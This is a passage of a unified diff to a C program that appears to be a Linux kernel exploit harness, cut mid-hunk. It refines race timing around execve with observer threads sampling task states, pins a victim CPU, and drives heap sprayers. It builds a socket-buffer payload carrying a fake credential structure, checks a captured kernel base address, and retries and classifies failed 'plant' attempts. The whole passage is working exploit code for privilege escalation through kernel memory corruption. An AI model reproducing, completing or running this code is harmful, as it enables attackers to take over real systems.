+                        armed = 1;
                     }
                 }
+                if (armed && o->crasher > 0)
+                    observer_release_crash(o);
             }
         }
         else if (!seen_run)
         {
-            int st = task_state(T);
-
             /* First sample after 'D' that is not 'D': the read lock is
              * released (the second hold is being handed the lock).  A 'Z'
              * sample means the run/exit window was missed; releasing then is
@@ -2888,15 +3039,6 @@ static void *leader_observer(void *x)
                 seen_run = 1;
                 if (g_stage_page)
                     atomic_store(&g_stage_page->t_leader_run, now_ns());
-            }
-        }
-        if (!seen_gone)
-        {
-            if (task_comm_yexec(T) == 1)
-            {
-                seen_gone = 1;
-                if (g_stage_page)
-                    atomic_store(&g_stage_page->t_leader_gone, now_ns());
             }
         }
         /*
@@ -2911,7 +3053,7 @@ static void *leader_observer(void *x)
         {
             if (!exec_d_deadline)
                 exec_d_deadline = now_ns() + 200000000ull;
-            if (task_state(T) == 'D')
+            if (st == 'D')
             {
                 seen_exec_d = 1;
                 if (g_stage_page)
@@ -2922,15 +3064,32 @@ static void *leader_observer(void *x)
         }
         if (seen_d && seen_run && seen_gone && seen_exec_d)
             break;
-        /* TIMER_OBS_SPIN=1: sample without sleeping from the exec's arm stamp
-         * to the pid exchange -- the window in which the old leader's read is
-         * supposed to be queued and visible as 'D'.  Diagnostic only: it
-         * burns one CPU and is never set by the app. */
-        if (!(spin && hist && g_stage_page && !seen_gone &&
-              atomic_load(&g_stage_page->t[4])))
-            usleep(200);
+        /* The arm-window spin (timer-core-state-d-hardening-plan §4 Change
+         * 3): while the exec is inside the first hold and the d arm has not
+         * seen its D, poll back to back instead of sleeping 200 us; before
+         * t4 and after seen_d/h1 the cadence stays.  TIMER_OBS_SPIN keeps
+         * its diagnostic shape. */
+        {
+            int arm_spin = g_stage_page && !seen_d &&
+                           g_arm_mode == TIMER_ARM_D &&
+                           atomic_load(&g_stage_page->t[4]) &&
+                           !atomic_load(&g_stage_page->t_h1_end);
+
+            if (!arm_spin &&
+                !(spin && hist && g_stage_page && !seen_gone &&
+                  atomic_load(&g_stage_page->t[4])))
+                usleep(200);
+        }
     }
     return NULL;
+}
+
+static void log_observer_cpu(const struct leader_obs *o)
+{
+    if (o->landed >= 0)
+        logf("[cpu] observer landed cpu%d\n", o->landed);
+    else
+        logf("[!] observer: no spare cpu; unpinned\n");
 }
 
 static void *kill_dump_thread(void *x)
@@ -3812,9 +3971,9 @@ static void log_obs_hist(int tag, const char *when);
 static void log_plant_stage(int tag, const char *when)
 {
     unsigned long long t1, t2, t3, t4, t5, cf, cx, tk, now;
-    unsigned long long th1, th2a, th2e, tld, trun, tlgo, ted, h2h;
+    unsigned long long th1, th2a, th2q, th2e, tld, trun, tlgo, ted, h2h;
     long long r2, r3, r4, r5, rcf, rcx, rk, kd, kz;
-    long long rh1, rh2a, rh2e, rld, rrun, rlgo, red;
+    long long rh1, rh2a, rh2q, rh2e, rld, rrun, rlgo, red;
     int krc, kerr;
 
     if (!g_stage_page)
@@ -3829,6 +3988,7 @@ static void log_plant_stage(int tag, const char *when)
     tk = atomic_load(&g_stage_page->t_kill);
     th1 = atomic_load(&g_stage_page->t_h1_end);
     th2a = atomic_load(&g_stage_page->t_h2_arm);
+    th2q = atomic_load(&g_stage_page->t_h2_queued);
     th2e = atomic_load(&g_stage_page->t_h2_end);
     tld = atomic_load(&g_stage_page->t_leader_d);
     trun = atomic_load(&g_stage_page->t_leader_run);
@@ -3849,6 +4009,7 @@ static void log_plant_stage(int tag, const char *when)
         rk = tk ? (long long)(tk - t1) / 1000 : -1;
         rh1 = th1 ? (long long)(th1 - t1) / 1000 : -1;
         rh2a = th2a ? (long long)(th2a - t1) / 1000 : -1;
+        rh2q = th2q ? (long long)(th2q - t1) / 1000 : -1;
         rh2e = th2e ? (long long)(th2e - t1) / 1000 : -1;
         rld = tld ? (long long)(tld - t1) / 1000 : -1;
         rrun = trun ? (long long)(trun - t1) / 1000 : -1;
@@ -3872,6 +4033,7 @@ static void log_plant_stage(int tag, const char *when)
         rk = tk ? (long long)(tk / 1000) : -1;
         rh1 = th1 ? (long long)(th1 / 1000) : -1;
         rh2a = th2a ? (long long)(th2a / 1000) : -1;
+        rh2q = th2q ? (long long)(th2q / 1000) : -1;
         rh2e = th2e ? (long long)(th2e / 1000) : -1;
         rld = tld ? (long long)(tld / 1000) : -1;
         rrun = trun ? (long long)(trun / 1000) : -1;
@@ -3898,20 +4060,23 @@ static void log_plant_stage(int tag, const char *when)
     logf("[stage] plant%d %s stage=%u err=%u timeout=%u hold=%lluus vmas=%u "
          "t1=%lld t2=%lld t3=%lld t4=%lld t5=%lld "
          "cf=%lld cx=%lld kill=%lld kd=%lld kz=%lld krc=%d kerr=%d "
-         "h1=%lld h2a=%lld h2e=%lld h2h=%llu d=%lld run=%lld gone=%lld "
-         "ed=%lld serr=%u ord=%d files=%d un=%d us(%s) arm=%s dph=%s krsn=%s\n",
+         "h1=%lld h2a=%lld h2q=%lld h2e=%lld h2h=%llu d=%lld run=%lld gone=%lld "
+         "ed=%lld serr=%u ord=%d files=%d un=%d us(%s) arm=%s dph=%s krsn=%s wq=%s\n",
          tag, when, atomic_load(&g_stage_page->stage),
          atomic_load(&g_stage_page->err), atomic_load(&g_stage_page->timeout),
          atomic_load(&g_stage_page->gate_hold_us),
          atomic_load(&g_stage_page->gate_vmas),
          (long long)(t1 ? 0 : -1), r2, r3, r4, r5, rcf, rcx, rk, kd, kz,
-         krc, kerr, rh1, rh2a, rh2e, h2h, rld, rrun, rlgo, red,
+         krc, kerr, rh1, rh2a, rh2q, rh2e, h2h, rld, rrun, rlgo, red,
          atomic_load(&g_stage_page->sched_err), g_order,
          atomic_load(&g_stage_page->prep_nfiles),
          atomic_load(&g_stage_page->prep_unshared),
          t1 ? "rel" : "abs", timer_arm_name(g_arm_mode),
          timer_d_phase_name(atomic_load(&g_stage_page->d_phase)),
-         timer_kill_reason_name(atomic_load(&g_stage_page->kill_reason)));
+         timer_kill_reason_name(atomic_load(&g_stage_page->kill_reason)),
+         atomic_load(&g_stage_page->h2_queued_wchan_ok)
+             ? g_stage_page->h2_queued_wchan
+             : "-");
     /*
      * The killable lockers' coverage at the kill.  L<i> is slot i's last
      * hold: in/out (us, relative to t1) and the hold count; held=1 means the
@@ -4083,7 +4248,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
             g_stage_page = sp;
     }
     if (g_stage_page)
+    {
         memset(g_stage_page, 0, PAGE);
+        /* The per-plant generation (never 0, never reused): helpers of an
+         * older plant see the mismatch and leave this page alone. */
+        atomic_store(&g_stage_page->gen, ++g_plant_gen);
+    }
     /* The ordered release needs the gate and one shared page (the gate's
      * second-hold handshake and the parent's observations).  Without either,
      * the old single-hold shape stays available as the diagnostic control. */
@@ -4118,6 +4288,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         run_target();
         _exit(115);
     }
+    (void)setpgid(T, T);
     close(ready_p[1]);
     close(ack_p[0]);
     close(tid_p[1]);
@@ -4134,27 +4305,27 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (read(ready_p[0], &ch, 1) != 1)
     {
         logf("[-] plant%d trigger never ready\n", tag);
-        kill(T, SIGKILL);
+        plant_kill_group(T);
         waitpid(T, NULL, 0);
         return;
     }
     trace_start();
     if (write(ack_p[1], "A", 1) != 1)
         logf("[-] ack failed\n");
-    struct plant_ids ids = {0, 0, 0, -1, -1};
+    struct plant_ids ids = {0, 0, 0, -1, -1, 0};
     int etid = 0;
     if (read(tid_p[0], &ids, sizeof(ids)) != sizeof(ids))
         logf("[-] exec tid not received\n");
     etid = ids.tid;
     if (ids.cpu < 0)
     {
-        kill(T, SIGKILL);
+        plant_kill_group(T);
         waitpid(T, NULL, 0);
         layout_fail("[-] layout: plant%d exec did not report its cpu\n", tag);
     }
     if (ids.cpu != g_cpus.victim)
     {
-        kill(T, SIGKILL);
+        plant_kill_group(T);
         waitpid(T, NULL, 0);
         layout_fail("[-] layout: plant%d exec landed cpu%d, victim cpu%d\n",
                     tag, ids.cpu, g_cpus.victim);
@@ -4163,14 +4334,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
     {
         if (g_gate_env && ids.crasher_cpu == g_cpus.victim)
         {
-            kill(T, SIGKILL);
+            plant_kill_group(T);
             waitpid(T, NULL, 0);
             layout_fail("[-] layout: plant%d crasher on the victim under "
                         "the gate\n", tag);
         }
         if (!g_gate_env && ids.crasher_cpu != g_cpus.victim)
         {
-            kill(T, SIGKILL);
+            plant_kill_group(T);
             waitpid(T, NULL, 0);
             layout_fail("[-] layout: plant%d crasher landed cpu%d, victim "
                         "cpu%d\n", tag, ids.crasher_cpu, g_cpus.victim);
@@ -4213,7 +4384,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (!nrec || !site0)
     {
         trace_stop();
-        kill(T, SIGKILL);
+        plant_kill_group(T);
         waitpid(T, NULL, 0);
         logf("[-] plant%d victim not captured (recs=%d)\n", tag, nrec);
         return;
@@ -4229,7 +4400,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             base > 0xffffffc000000000ULL)
         {
             trace_stop();
-            kill(T, SIGKILL);
+            plant_kill_group(T);
             waitpid(T, NULL, 0);
             logf("[-] plant%d bad base=%#llx ns=%d np=%d recs=%d\n",
                  tag, base, ns, np, nrec);
@@ -4252,7 +4423,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (nkeep <= VICTIM_IDX)
     {
         trace_stop();
-        kill(T, SIGKILL);
+        plant_kill_group(T);
         waitpid(T, NULL, 0);
         logf("[-] plant%d victim index missing (kept=%d)\n", tag, nkeep);
         return;
@@ -4283,7 +4454,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         payload = malloc(SOCKBUF);
         if (!payload)
         {
-            kill(T, SIGKILL);
+            plant_kill_group(T);
             waitpid(T, NULL, 0);
             return;
         }
@@ -4316,7 +4487,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             {
                 logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
                      tag, off);
-                kill(T, SIGKILL);
+                plant_kill_group(T);
                 waitpid(T, NULL, 0);
                 free(payload);
                 payload = NULL;
@@ -4339,7 +4510,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             }
             if (!fit)
             {
-                kill(T, SIGKILL);
+                plant_kill_group(T);
                 waitpid(T, NULL, 0);
                 free(payload);
                 payload = NULL;
@@ -4450,6 +4621,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
     {
         obs.target = (int)T;
         obs.crasher = ids.crasher;
+        obs.locker0 = ids.locker0;
+        obs.landed = -1;
         {
             const char *e = getenv("TIMER_OBS_HIST");
 
@@ -4530,6 +4703,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         {
             atomic_store(&g_obs_stop, 1);
             pthread_join(obs_th, NULL);
+            log_observer_cpu(&obs);
         }
         atomic_store(&g_burst, 1); /* TAXONOMY BUILD: unblock the sprayers */
         atomic_store(&g_stop_spray, 1);
@@ -4547,6 +4721,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     {
         atomic_store(&g_obs_stop, 1);
         pthread_join(obs_th, NULL);
+        log_observer_cpu(&obs);
     }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
          tag, T, etid, si.si_code, si.si_status);
@@ -4582,52 +4757,67 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
             /* execve succeeded: no stale node, safe to reap and retry.  The
              * crash was never released (the gate failed closed, or the crash
-             * lost the line); stop the crasher rather than let it spin out its
-             * wait on the old mm. */
-            if (g_order && ids.crasher > 0)
-                (void)kill(ids.crasher, SIGKILL);
-            waitpid(T, &st, 0);
-            logf("[-] plant%d exec succeeded (status=%d); retryable\n",
-                 tag, si.si_status);
-            res->retry = 1;
-            /* The explicit verdict: the killer's reason and the observer's
-             * D phase decide the next arm in stage_write (timer_arm_next());
-             * no timestamp comparison. */
+             * lost the line); classify from the records first (the killer may
+             * still be finishing its arm wait in the same process group that
+             * the teardown below kills), then tear down the whole plant group
+             * (T plus its CLONE_VM helpers) so no helper lingers on the
+             * shared page. */
             res->arm = g_arm_mode;
             if (g_stage_page)
             {
-                /* The killer is a helper that may still be in its own arm
-                 * wait when the victim is reaped; wait briefly for its
-                 * recorded reason before classifying (the arm wait is
-                 * bounded at 50 ms and the killer stores the reason before
-                 * it exits, so the failed-plant cost stays small). */
-                if (TRIGGER == TRIGGER_KILLABLE)
+                res->d_phase = atomic_load(&g_stage_page->d_phase);
+                if (TRIGGER == TRIGGER_CORE_STATE)
                 {
+                    /* Core_state verdict from the records: the arm stamp
+                     * (second_hold) and the crash release (t_crash_flag). */
+                    res->kill_reason =
+                        atomic_load(&g_stage_page->kill_reason);
+                    res->outcome = timer_core_state_outcome(
+                        atomic_load(&g_stage_page->arm_stamped),
+                        atomic_load(&g_stage_page->t_crash_flag) != 0);
+                }
+                else
+                {
+                    /* The killer is a helper that may still be in its own
+                     * arm wait when the victim is reaped; wait briefly for
+                     * its recorded reason before classifying (the arm wait
+                     * is bounded at ARM_WAIT_MS and the killer stores the
+                     * reason before it exits, so the failed-plant cost stays
+                     * small). */
                     unsigned long long kr_deadline =
                         now_ns() + 120000000ull;
 
                     while (!atomic_load(&g_stage_page->kill_reason) &&
                            now_ns() < kr_deadline)
                         usleep(1000);
+                    res->kill_reason =
+                        atomic_load(&g_stage_page->kill_reason);
+                    switch (res->kill_reason)
+                    {
+                    case TIMER_KILLED:
+                        res->outcome = TIMER_PLANT_EXEC_SUCCEEDED_KILLED;
+                        break;
+                    case TIMER_KILL_NO_ARM:
+                        res->outcome = TIMER_PLANT_ARM_NOT_STAMPED;
+                        break;
+                    case TIMER_KILL_T4_AFTER_H1:
+                        res->outcome = TIMER_PLANT_T4_AFTER_H1;
+                        break;
+                    default:
+                        res->outcome = TIMER_PLANT_KILLER_MISSING;
+                        break;
+                    }
                 }
-                res->d_phase = atomic_load(&g_stage_page->d_phase);
-                res->kill_reason = atomic_load(&g_stage_page->kill_reason);
             }
-            switch (res->kill_reason)
+            else
             {
-            case TIMER_KILLED:
-                res->outcome = TIMER_PLANT_EXEC_SUCCEEDED_KILLED;
-                break;
-            case TIMER_KILL_NO_ARM:
-                res->outcome = TIMER_PLANT_ARM_NOT_STAMPED;
-                break;
-            case TIMER_KILL_T4_AFTER_H1:
-                res->outcome = TIMER_PLANT_T4_AFTER_H1;
-                break;
-            default:
                 res->outcome = TIMER_PLANT_KILLER_MISSING;
-                break;
             }
+            plant_kill_group(T);
+            waitpid(T, &st, 0);
+            logf("[-] plant%d exec succeeded (status=%d); retryable\n",
+                 tag, si.si_status);
+            res->retry = 1;
             free(payload);
             return;
         }
